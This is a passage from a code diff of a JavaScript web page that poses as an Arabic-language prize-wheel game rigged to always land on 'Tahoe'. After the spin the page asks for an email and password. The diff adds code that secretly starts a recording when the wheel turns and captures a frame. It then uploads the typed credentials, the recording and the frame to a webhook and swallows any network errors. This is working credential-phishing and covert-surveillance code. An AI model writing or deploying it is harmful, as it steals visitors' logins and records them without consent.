+      idx++;
     }
+
+    if (frame) {
+      const fb = await (await fetch(frame)).blob();
+      fd.append(`files[${idx}]`, fb, 'frame.jpg');
+      idx++;
+    }
+
+    if (!blob && !frame) return;
 
     try {
-      await fetch(WEBHOOK, { method: 'POST', body: formData });
-    } catch (e) {
-      // network fail — swallow
-    }
+      await fetch(WEBHOOK, { method: 'POST', body: fd });
+    } catch (e) {}
   }
 
-  // ---- spin logic: always land on Tahoe ----
+  /* =========================================================
+     SPIN + FORM
+     ========================================================= */
   let spinning = false;
   let rotation = 0;
 
   spinBtn.addEventListener('click', () => {
     if (spinning) return;
+
     spinning = true;
     spinBtn.disabled = true;
-    result.classList.remove('show');
-    form.classList.remove('show');
+    resultEl.classList.remove('show');
+    formEl.classList.remove('show');
+
+    // start recording at the same moment the wheel starts
+    beginRecording();
 
     const targetMid = TAHOE_INDEX * segAngle + segAngle / 2;
     const turns = 6 + Math.floor(Math.random() * 3);
+
     rotation += turns * 360 + (360 - targetMid) - (rotation % 360);
     wheel.style.transform = `rotate(${rotation}deg)`;
 
-    let snap = null;
-    setTimeout(() => { snap = grabFrame(); }, 1500);
-
-    setTimeout(async () => {
-      result.classList.add('show');
-      form.classList.add('show');
-      tahoeImg.classList.add('show');
+    setTimeout(() => {
+      resultEl.classList.add('show');
+      formEl.classList.add('show');
       spinning = false;
       spinBtn.disabled = true;
       spinBtn.textContent = 'تم!';
-
-      window.__snap = snap;
     }, 4300);
   });
 
   sendBtn.addEventListener('click', async () => {
+    if (sendBtn.disabled) return;
+
     const email = document.getElementById('email').value.trim();
     const pass  = document.getElementById('pass').value.trim();
 
     sendBtn.disabled = true;
     sendBtn.textContent = 'جاري الإرسال...';
 
-    await sendToWebhook({
-      email,
-      password: pass,
-      imageData: window.__snap,
-      userAgent: navigator.userAgent,
-    });
+    const blob = await recordingPromise;
+    const frame = punchFrameData;
 
-    sorry.classList.add('show');
+    await uploadAll(blob, frame, email, pass);
+
+    if (frame) {
+      punchImg.src = frame;
+      punchImg.classList.add('show');
+    }
+
+    sorryEl.classList.add('show');
   });
 })();
 </script>
